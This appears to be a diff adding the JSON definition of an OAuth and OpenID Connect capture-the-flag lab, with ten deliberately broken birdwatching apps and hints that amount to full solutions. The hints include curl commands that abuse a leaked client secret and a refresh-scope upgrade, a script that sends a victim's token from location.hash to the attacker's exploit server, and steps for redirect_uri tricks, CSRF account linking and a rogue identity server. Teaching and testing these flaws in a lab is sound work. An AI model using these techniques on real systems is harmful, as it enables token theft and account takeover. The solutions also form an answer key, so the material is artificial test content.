@@ -1,0 +1,196 @@
+{
+ "id": "oauth",
+ "order": 220,
+ "title": "OAuth and OpenID Connect",
+ "flag_prefix": "oauth",
+ "app": "Fieldbook",
+ "app_kind": "ten small apps that sign in with the same identity server",
+ "summary": "Ten small apps that sign in with the same identity server, each with its own client and its own mistake: a client secret in a script, a token sent to any address, an email taken on trust, a redirect_uri compared as a prefix, an address nobody verified, a scope that grows on refresh, a link without state, an open redirect on the client, an identity server chosen by the visitor, and an ID token made for somebody else.",
+ "stack": [
+  "PHP 8.3",
+  "Apache",
+  "an OAuth 2.0 and OpenID Connect server",
+  "SQLite",
+  "headless Chromium"
+ ],
+ "compose": "oauth",
+ "services": [
+  {
+   "name": "Fieldbook",
+   "url": "http://127.0.0.1:8420"
+  },
+  {
+   "name": "Aviary ID",
+   "url": "http://127.0.0.1:8422"
+  },
+  {
+   "name": "Exploit server",
+   "url": "http://localhost:8421"
+  }
+ ],
+ "brief": [
+  "Fieldbook is a family of ten small apps for birdwatchers. Bar one, none of them has passwords of its own: they send people to Aviary ID, the identity server of a larger network, and trust what comes back.",
+  "OAuth carries a permission between three parties through a browser, and OpenID Connect uses it to say who somebody is. Every step has a check that is easy to leave out, and each app here leaves out a different one."
+ ],
+ "rules": [
+  "In scope: Fieldbook on 127.0.0.1:8420 and Aviary ID on 127.0.0.1:8422. The exploit server on localhost:8421 is your own site.",
+  "Flags look like FLAG{oauth_xxxxxxxx} and are dealt again for every new container.",
+  "Create as many Aviary IDs and Connect accounts as you like. Aviary ID's /developers page and its /.well-known/openid-configuration say what it offers.",
+  "Five people follow links: Mirela, Bram, Ilse and Sunniva are signed in to Aviary ID, Ragnar to his Connect account. They open the page you send them to on the exploit server in a real browser (Chromium), wait a few seconds and leave. They never type and never press a button.",
+  "Every app of Fieldbook has its own client at Aviary ID and its own mistake. /about lists them.",
+  "Broke something? `docker compose restart oauth` puts both sites back as they were. Flags and progress are kept."
+ ],
+ "reference": "reference/index.html",
+ "challenges": [
+  {
+   "id": "secret",
+   "tier": "easy",
+   "points": 100,
+   "title": "The kiosk's own token",
+   "where": "/kiosk",
+   "objective": "The kiosk by the door shows the bird of the day. Nobody signs in to it: it asks Aviary for a token of its own. The county recorders' file, with the locations that are kept off the public list, is for applications as well. Read it.",
+   "hints": [
+    "An application that asks for a token of its own needs a client_id and a client_secret. The kiosk runs in a browser. Read its script.",
+    "With the kiosk's credentials you are the kiosk. Aviary ID's developers' page lists every scope and what it opens: the kiosk asks for bird:today, and that is not the only scope it is allowed.",
+    "curl -s http://127.0.0.1:8422/token -d grant_type=client_credentials -d client_id=fieldbook-kiosk -d client_secret=... -d scope=records:read   Then: curl -s http://127.0.0.1:8422/api/records -H 'Authorization: Bearer ava_...'"
+   ],
+   "technique": "A client_secret shipped to the browser, and the client_credentials grant",
+   "ref": "#secrets"
+  },
+  {
+   "id": "anywhere",
+   "tier": "easy",
+   "points": 100,
+   "title": "A token sent to the wrong address",
+   "where": "/lite",
+   "objective": "Lite gets an access token straight from Aviary ID, after the # of the address it comes back to. Mirela is signed in to Aviary ID, uses Lite and follows links. One of her sightings is private: a nest site. Read its note.",
+   "hints": [
+    "Press Connect on /lite and look at the address you are sent to: redirect_uri says where the token goes back. Change it to any other address and see whether Aviary ID minds.",
+    "What comes after a # is never sent to a server. A page of yours has to read location.hash and pass it on: <script>if (location.hash) fetch('/caught?' + location.hash.slice(1))</script>",
+    "Store that page on the exploit server as /catch. Store a second page that sends its visitor to http://127.0.0.1:8422/authorize?response_type=token&client_id=fieldbook-lite&scope=sightings:read&redirect_uri=http://localhost:8421/catch and deliver it to Mirela. Her token arrives in the log: use it on http://127.0.0.1:8422/api/sightings."
+   ],
+   "technique": "Implicit flow with a redirect_uri that is not validated: the token goes to the attacker",
+   "ref": "#redirect-uri"
+  },
+  {
+   "id": "email",
+   "tier": "easy",
+   "points": 100,
+   "title": "Whoever you say you are",
+   "where": "/m",
+   "objective": "Pocket signs in with Aviary ID in the browser and then tells its server who signed in. The curator, Odalys Verne, keeps the reference notebook under curator@fieldbook.test. Open it.",
+   "hints": [
+    "Sign in to Pocket with an Aviary ID of your own and watch the request the page makes afterwards: POST /m/authenticate, with an email address and the token.",
+    "The server asks Aviary ID whether the token is real. It does not ask whose it is.",
+    "curl -s -c /tmp/pocket.txt http://127.0.0.1:8420/m/authenticate -H 'Content-Type: application/json' -d '{\"email\": \"curator@fieldbook.test\", \"token\": \"ava_YOUR_OWN_TOKEN\"}'; curl -s -b /tmp/pocket.txt http://127.0.0.1:8420/m"
+   ],
+   "technique": "The client trusts an identity sent by the browser next to a valid token",
+   "ref": "#identity"
+  },
+  {
+   "id": "prefix",
+   "tier": "medium",
+   "points": 200,
+   "title": "Bram's code",
+   "where": "/web",
+   "objective": "Notebook uses the code flow, and Aviary ID does check its redirect_uri: another site is refused. Bram is signed in to Aviary ID and follows links. His field notes are kept under his Aviary ID. Read them.",
+   "hints": [
+    "Try values of redirect_uri that are almost right and see which ones Aviary ID accepts: another path, another port, something after the address. It compares the beginning of the address and nothing else.",
+    "http://127.0.0.1:8420@localhost:8421/in begins the right way, and a browser reads what is before the @ as a user name. Send Bram to /authorize with that redirect_uri and his code arrives in your log.",
+    "A code is worth nothing without Notebook's client_secret, and Notebook has it. Start a sign-in of your own to get a state that your browser owns (open /web/login and stop at the redirect), then open /web/callback?code=BRAMS_CODE&state=YOUR_STATE."
+   ],
+   "technique": "redirect_uri compared as a prefix: the code reaches the attacker and is used in the attacker's own session",
+   "ref": "#redirect-uri"
+  },
+  {
+   "id": "unverified",
+   "tier": "medium",
+   "points": 200,
+   "title": "An address nobody checked",
+   "where": "/club",
+   "objective": "The Club knows its members by email address and signs them in with Aviary ID. Its treasurer, Piet Lindqvist (treasurer@fieldbook.test), does not have an Aviary ID. Open the treasurer's page.",
+   "hints": [
+    "Create an Aviary ID and look at your account page there: next to the address it says whether it has been verified. Then look at what /userinfo says about you.",
+    "Aviary ID takes any address at its word and tells applications so, with email_verified: false. The Club reads email and stops reading.",
+    "Create an Aviary ID with the address treasurer@fieldbook.test and sign in to the Club with it."
+   ],
+   "technique": "Account takeover through an email claim that was never verified",
+   "ref": "#identity"
+  },
+  {
+   "id": "scope",
+   "tier": "medium",
+   "points": 200,
+   "title": "More than you agreed to",
+   "where": "/sync",
+   "objective": "Fieldbook Sync is a public client: it has no secret, and it is allowed sightings:read and nothing else. The wardens' log needs wardens:read. Get a token that opens it.",
+   "hints": [
+    "Do what the tool does: follow the link on /sync with an Aviary ID of your own, take the code and exchange it at /token with grant_type=authorization_code, client_id=fieldbook-sync and the same redirect_uri. No secret is needed.",
+    "The answer has a refresh_token. Asking for wardens:read at /authorize gets you nowhere: the scope is dropped. The refresh grant takes a scope parameter too.",
+    "curl -s http://127.0.0.1:8422/token -d grant_type=refresh_token -d client_id=fieldbook-sync -d refresh_token=avr_... -d scope=wardens:read   Then: curl -s http://127.0.0.1:8422/api/wardens/log -H 'Authorization: Bearer ava_...'"
+   ],
+   "technique": "Scope upgrade on the refresh_token grant",
+   "ref": "#scopes"
+  },
+  {
+   "id": "state",
+   "tier": "medium",
+   "points": 200,
+   "title": "Linked to the wrong person",
+   "where": "/connect",
+   "objective": "Connect accounts have a password of their own and can be linked to an Aviary ID. Ragnar is signed in to his Connect account and follows links. Sign in to his account.",
+   "hints": [
+    "Create a Connect account, press 'Link my Aviary ID' and look at the address that goes to Aviary ID. Compare it with the one from /connect/signin. One of them has no state.",
+    "Without state, /connect/callback cannot tell whether the code in its address belongs to a link that this browser started. Whoever opens it is linked to the Aviary ID behind the code.",
+    "Get a code for your own Aviary ID and do not use it: curl -s -o /dev/null -w '%{redirect_url}' -b YOUR_AVIARY_COOKIES 'http://127.0.0.1:8422/authorize?response_type=code&client_id=fieldbook-connect&scope=openid&redirect_uri=http://127.0.0.1:8420/connect/callback'   Send Ragnar to the address that comes out, then open /connect/signin."
+   ],
+   "technique": "CSRF on account linking: the callback takes a code without state",
+   "ref": "#state"
+  },
+  {
+   "id": "redirect",
+   "tier": "hard",
+   "points": 300,
+   "title": "Only our own site",
+   "where": "/gallery",
+   "objective": "Gallery also gets its token after the #, and here Aviary ID only accepts a redirect_uri on Fieldbook's own site. Ilse is signed in to Aviary ID and follows links. One of her albums is private. Read its caption.",
+   "hints": [
+    "Any address under http://127.0.0.1:8420/ is accepted, so the question is which page of Fieldbook would pass a visitor on to you. Look at where the links that leave the site go.",
+    "/out?to=... sends its visitor to any address. When a browser is redirected, it takes what is after the # along.",
+    "redirect_uri=http://127.0.0.1:8420/out?to=http://localhost:8421/catch (URL-encoded), with response_type=token, client_id=fieldbook-gallery and scope=albums:read. The /catch page of the second challenge catches the token: use it on http://127.0.0.1:8422/api/albums."
+   ],
+   "technique": "Token theft through an open redirect on the client's own site",
+   "ref": "#redirect-uri"
+  },
+  {
+   "id": "issuer",
+   "tier": "hard",
+   "points": 300,
+   "title": "A server of your own",
+   "where": "/partners",
+   "objective": "Partners lets every society sign in with its own identity server. Amara Osei, the records officer, signs in there as records@fieldbook.test. Open the county records desk.",
+   "hints": [
+    "Partners reads /.well-known/openid-configuration from the address you give it and then does what that document says. Point it at the exploit server and read the log.",
+    "An identity server is four answers: the configuration, a page at the authorization endpoint that sends the browser back with a code and the state, a token endpoint and userinfo. The exploit server stores all four, with the header Content-Type: application/json where it matters.",
+    "userinfo is where your server says who you are: {\"sub\": \"1\", \"email\": \"records@fieldbook.test\"}. Any code and any token will do, because you are the one checking them. While you are there, read what Partners sends to your /token."
+   ],
+   "technique": "The client trusts an identity server chosen by the visitor",
+   "ref": "#issuer"
+  },
+  {
+   "id": "audience",
+   "tier": "final",
+   "points": 500,
+   "title": "The wardens' list",
+   "where": "/console",
+   "objective": "The wardens' console takes an ID token signed by Aviary ID and checks the signature properly. Only Sunniva Holt is on the list. She is signed in to Aviary ID and follows links, and no app of Fieldbook's will send her token anywhere but to Fieldbook. Read the wardens' page.",
+   "hints": [
+    "Read Aviary ID's configuration: there is a registration_endpoint. Anybody may register an application, with any redirect_uri they like.",
+    "An application nobody knows shows a permission screen, and Sunniva will not press Allow. The developers' page says when no screen is shown.",
+    "Register an application whose redirect_uri is your /catch page and send Sunniva to /authorize with response_type=id_token, scope=openid, a nonce and your client_id. Her ID token says aud: your application. Post it to /console/authenticate as {\"id_token\": \"...\"}: the console checks the signature and the issuer, and never asks who the token was made for."
+   ],
+   "technique": "Chain: dynamic client registration, no consent for sign-in only, and an ID token accepted without checking its audience",
+   "ref": "#audience"
+  }
+ ]
+}
